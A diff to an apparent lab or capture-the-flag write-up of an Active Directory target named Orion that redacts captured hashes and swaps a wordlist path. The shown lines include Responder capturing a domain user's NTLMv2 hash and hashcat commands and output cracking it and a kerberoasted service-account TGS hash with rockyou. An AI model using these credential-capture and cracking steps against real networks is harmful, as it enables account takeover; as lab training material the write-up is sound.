@@ -883,14 +883,14 @@ Generation Complete.
 [!] Error starting UDP server on port 5353, check permissions or other servers running.
 [SMB] NTLMv2-SSP Client   : 10.0.0.6
 [SMB] NTLMv2-SSP Username : ORION\b.williams
-[SMB] NTLMv2-SSP Hash     : b.williams::ORION:a0c62aed1a1b4dd5:C20CA3FA0BEF1795F1EA9AC614C4D964:[REDACTED]
+[SMB] NTLMv2-SSP Hash     : b.williams::ORION:a0c62aed1a1b4dd5:[REDACTED]:[REDACTED]
 ```
 
 Responder captured the authentication attempt, providing the first set of domain credentials.
 
 ```zsh
 ┌──(tr3m0x㉿kali)-[~/Security/HackSmarter/Orion]
-└─$ hashcat 'b.williams::ORION:a0c62aed1a1b4dd5:C20CA3FA0BEF1795F1EA9AC614C4D964:[REDACTED]' Security/rockyou.txt
+└─$ hashcat 'b.williams::ORION:a0c62aed1a1b4dd5:[REDACTED]:[REDACTED]' /usr/share/wordlists/rockyou.txt
 hashcat (v7.1.2) starting in autodetect mode
 
 Successfully initialized the NVIDIA main driver CUDA runtime library.
@@ -941,21 +941,21 @@ Watchdog: Temperature abort trigger set to 90c
 Host memory allocated for this attack: 904 MB (7253 MB free)
 
 Dictionary cache hit:
-* Filename..: Security/rockyou.txt
+* Filename..: /usr/share/wordlists/rockyou.txt
 * Passwords.: 14344385
 * Bytes.....: 139921507
 * Keyspace..: 14344385
 
-B.WILLIAMS::ORION:a0c62aed1a1b4dd5:c20ca3fa0bef1795f1ea9ac614c4d964:[REDACTED]:[REDACTED]
+B.WILLIAMS::ORION:a0c62aed1a1b4dd5:[REDACTED]:[REDACTED]
 
 Session..........: hashcat
 Status...........: Cracked
 Hash.Mode........: 5600 (NetNTLMv2)
-Hash.Target......: B.WILLIAMS::ORION:a0c62aed1a1b4dd5:c20ca3fa0bef1795...000000
+Hash.Target......: B.WILLIAMS::ORION:a0c62aed1a1b4dd5:[REDACTED]:[REDACTED]
 Time.Started.....: Sat Dec  5 15:06:46 2026 (0 secs)
 Time.Estimated...: Sat Dec  5 15:06:46 2026 (0 secs)
 Kernel.Feature...: Pure Kernel (password length 0-256 bytes)
-Guess.Base.......: File (Security/rockyou.txt)
+Guess.Base.......: File (/usr/share/wordlists/rockyou.txt)
 Guess.Queue......: 1/1 (100.00%)
 Speed.#01........: 82915.2 kH/s (2.70ms) @ Accel:762 Loops:1 Thr:64 Vec:1
 Recovered........: 1/1 (100.00%) Digests (total), 1/1 (100.00%) Digests (new)
@@ -1116,7 +1116,7 @@ We got the svc-onboarding hash.
 I attempted to crack the TGS hash offline.
 
 ```zsh
-hashcat '$krb5tgs$23$*svc-onboarding$ORION.LOCAL$orion.local\svc-onboarding*$9036badd056c34a9bb0717822816cd0d$[REDACTED]' Security/rockyou.txt
+hashcat '$krb5tgs$23$*svc-onboarding$ORION.LOCAL$orion.local\svc-onboarding*$9036badd056c34a9bb0717822816cd0d$[REDACTED]' /usr/share/wordlists/rockyou.txt
 hashcat (v7.1.2) starting in autodetect mode
 
 Successfully initialized the NVIDIA main driver CUDA runtime library.
@@ -1167,7 +1167,7 @@ Watchdog: Temperature abort trigger set to 90c
 Host memory allocated for this attack: 775 MB (6653 MB free)
 
 Dictionary cache hit:
-* Filename..: Security/rockyou.txt
+* Filename..: /usr/share/wordlists/rockyou.txt
 * Passwords.: 14344385
 * Bytes.....: 139921507
 * Keyspace..: 14344385
@@ -1181,7 +1181,7 @@ Hash.Target......: $krb5tgs$23$*svc-onboarding$ORION.LOCAL$orion.local...2d8bfd
 Time.Started.....: Sat Dec  5 15:19:09 2026 (0 secs)
 Time.Estimated...: Sat Dec  5 15:19:09 2026 (0 secs)
 Kernel.Feature...: Pure Kernel (password length 0-256 bytes)
-Guess.Base.......: File (Security/rockyou.txt)
+Guess.Base.......: File (/usr/share/wordlists/rockyou.txt)
 Guess.Queue......: 1/1 (100.00%)
 Speed.#01........: 29937.7 kH/s (7.84ms) @ Accel:1024 Loops:1 Thr:32 Vec:1
 Recovered........: 1/1 (100.00%) Digests (total), 1/1 (100.00%) Digests (new)
